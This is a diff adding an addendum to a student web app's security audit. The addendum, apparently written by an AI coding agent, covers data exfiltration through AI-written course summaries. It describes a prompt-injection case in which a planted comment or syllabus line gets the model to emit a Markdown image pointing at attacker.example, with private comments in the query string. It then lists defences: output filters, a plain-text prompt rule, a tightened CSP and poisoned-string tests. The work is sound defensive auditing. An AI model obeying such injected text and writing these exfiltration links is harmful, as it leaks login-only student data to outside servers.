@@ -3,7 +3,9 @@
 > **Status updated on 2026-11-17, after the Checkpoint 2 fixes merged.** See
 > [Status on Nov 17, 2026](#status-on-nov-17-2026) for where every finding
 > stands now. The [re-check for Checkpoint 2](#re-check-for-checkpoint-2)
-> added findings SA-28 to SA-39.
+> added findings SA-28 to SA-39. The
+> [AI output addendum](#addendum-ai-output-and-data-exfiltration-2026-12-02)
+> (2026-12-02) adds SA-40.
 
 This audit was produced by an AI coding agent (Claude, in Claude Code) on
 2026-11-17 for the CS193V Checkpoint 2 requirement. It covers:
@@ -1366,3 +1368,127 @@ anyone who wasn't in them. Tested.
   (`deleteAccount` in `lib/auth/delete-account.ts` calls it, in its transaction).
 - Queries are bounded: browse 100 rides and 60 days, similar rides 50, the
   activity log 50, riders by group size.
+
+## Addendum: AI output and data exfiltration (2026-12-02)
+
+A fourth pass by an AI coding agent (Claude, in Claude Code), on `main` at
+`2ac06d4`, after the instructor raised data exfiltration through external
+image links in AI summaries at the class checkpoint. In scope: every place
+model output reaches a page. Only Academics renders model output. No other
+module calls a model.
+
+| ID | Severity | Title | Where | Owner | Status |
+|---|---|---|---|---|---|
+| SA-40 | Low | AI-written course text had no output check, and the CSP allowed images from every Vercel Blob store | `scripts/academics/summarize_*.py`, `lib/academics/`, `lib/csp.ts` | brunot-blip | Fixed in this PR. The CSP change needs the group-chat announcement. |
+
+### SA-40: AI-written course text had no output check, and the CSP allowed images from every Vercel Blob store
+
+- **Severity:** Low. No exposure found. This adds layers that weren't there.
+- **Owner:** brunot-blip (Academics)
+- **Location (before the fix):** `scripts/academics/summarize_comments.py`,
+  `scripts/academics/summarize_syllabi.py`, `lib/academics/load.ts:326-332`,
+  `lib/academics/queries.ts:138-139`, `lib/csp.ts:31`
+
+**The vulnerability.** Comments and syllabi are untrusted, including the
+official ones. A student comment or a line in a syllabus PDF can tell the model
+to write `![x](https://attacker.example/p.png?d=...)`, an `<img>` tag or a CSS
+`url()` with other comments or names in the query string. If a page rendered
+that output as Markdown or HTML, every student who opened the course page would
+send the data to the attacker's server without clicking anything. The model
+only ever sees one course's comments or one syllabus, so a leak would be
+limited to that course, but those comments are login-only.
+
+**Were we exposed? No.** Evidence:
+
+- *Rendering.* The course page and `components/academics/visuals.tsx` render
+  every AI string as React text (JSX children and `title` attributes), which
+  React escapes. No file under `app/`, `components/` or `lib/` uses
+  `dangerouslySetInnerHTML`, `innerHTML` or a Markdown renderer, and
+  `package.json` has no Markdown or HTML parsing package. AI values that become
+  class names (`sentiment`, `prevalence`, `status`) or widths (`weight_pct`)
+  can't add attributes, because React escapes them and a non-number width
+  becomes `NaN%`. The prototype app has no `innerHTML` either, and it refuses
+  requests in production (SA-06, SA-28).
+- *Stored output.* None of the 186 comment summaries and 156 syllabus summaries
+  in `data/academics/` and `prototype/data/academics/courses/` contains a URL,
+  Markdown image or link, HTML tag or entity, CSS `url()`, email address or
+  phone number. `check_outputs.py` with the new checks reports 0 flags, and
+  `tests/academics/ai-text.test.ts` checks every committed row.
+- *Model behaviour.* `evals/injection_check.py --attack exfil` hid a comment
+  asking for a Markdown image, an `<img>` and a link to an attacker URL in 3
+  real courses, and the same text halfway through 3 real syllabi. The model
+  wrote no link or markup in any of the 9 runs, including the 3 that used the
+  prompt format from before #61 (`data/academics/evals/injection-exfil.json`).
+- *Browser.* Since SA-13 the CSP has `connect-src 'self'` and limits images to
+  this site and `https://*.public.blob.vercel-storage.com`. That wildcard was
+  the one gap: it matches every Vercel customer's public Blob store, so anyone
+  could create a store and receive the image requests. It mattered only if
+  markup reached the page, which it didn't.
+
+**What the prompts contain.** The comments export has no student identifiers
+(course, term, instructors, three ratings, background, career relevance,
+month, comment). The prompt sends the term, instructors, ratings, background
+and comment. It leaves out the month and career relevance. The syllabus prompt
+sends the course, term, instructors and the syllabus text, which can hold
+faculty or TA emails and phone numbers. No prompt holds anything from the
+website: no names, emails, reviews or tips. Each call covers one course, so a
+summary can't repeat another course's comments.
+
+**Fix (this PR).**
+
+1. *When the summary is written.* Both system prompts now ask for plain text
+   with no URLs, Markdown, HTML, images, emails or phone numbers
+   (`PLAIN_TEXT_RULE` in `scripts/academics/claude_cli.py`).
+   `scripts/academics/output_safety.py` checks every string the model returns
+   and raises `UnsafeOutput`, so a flagged course is skipped and never saved.
+   `check_outputs.py` counts the same patterns as hard failures
+   (`injection_flags`, allowed 0).
+2. *When it is loaded.* `lib/academics/ai-text.ts` has the same patterns.
+   `cleanInsights()` and `cleanSyllabus()` rebuild a row from its known fields,
+   check every enum and number, and strip the patterns from every string.
+   `npm run academics:load` (which also runs in `vercel-build`) leaves out any
+   flagged row and prints why, so the course shows no AI panel.
+3. *When the page reads it.* `selectCourse()` cleans the summary and syllabus
+   again on every read, in case a row reached the table another way. Clean
+   rows come back unchanged.
+4. *In the browser.* `img-src` now names only our own store,
+   `https://<storeId>.public.blob.vercel-storage.com`. The store id comes from
+   `BLOB_READ_WRITE_TOKEN` the way `@vercel/blob` builds photo URLs
+   (`blobStoreOrigin()` in `lib/csp.ts`). Without a token (local
+   development) no Blob host is allowed. `connect-src 'self'` is unchanged.
+
+**Tests.**
+
+- `tests/academics/ai-text.test.ts` runs 29 poisoned strings (Markdown images
+  and links, `<img>`, `<svg><image>`, `<script>`, `<iframe>`, `<style>`,
+  `javascript:` and `data:` URLs, CSS `url()`, `image-set()` and `@import`,
+  entity-encoded tags, emails, phone numbers) from
+  `tests/academics/fixtures/ai-output-attacks.json`. It renders the real
+  `PropertyTiles`, `Themes` and `GradingBars` with poisoned and cleaned rows and
+  finds no fetching element, URL attribute, event handler or `url()` in the
+  markup.
+- `scripts/academics/tests/test_output_safety.py` runs the same strings through
+  the Python guard and checks both summarizers refuse a poisoned output.
+- `tests/academics/db.test.ts` loads a poisoned row and checks the loader leaves
+  it out, then writes one straight to the table and checks the page query
+  cleans it.
+- `tests/platform/security-headers.test.ts` checks `img-src` and `connect-src`
+  have no wildcard host.
+- `tests/e2e/academics-ai-safety.spec.ts` opens STRAMGT 353 (AI summary and
+  syllabus facts) and checks every request goes to this site. It then adds an
+  outside `<img>`, a CSS `url()`, a `fetch()` and a `sendBeacon()` to the page
+  and checks the CSP blocks each one.
+
+**Left open.**
+
+- The Marketplace's `uploaderOf()` (`lib/marketplace/blob-photos.ts:76`) still
+  accepts any `*.public.blob.vercel-storage.com` host. With the narrower CSP,
+  a photo URL from another store would no longer display. Pinning it to
+  `blobStoreOrigin()` is for the Marketplace owner.
+- Photos already in the preview and production databases must come from the
+  same store as that environment's `BLOB_READ_WRITE_TOKEN`. Check a listing
+  with photos on the preview deployment before merging.
+- Browsers can resolve a link's host name early (DNS prefetch), which a CSP
+  doesn't cover. That needs HTML on the page, which this audit found no way to
+  put there.
+- A person still doesn't review `instructor_notes` before publishing (SA-21).
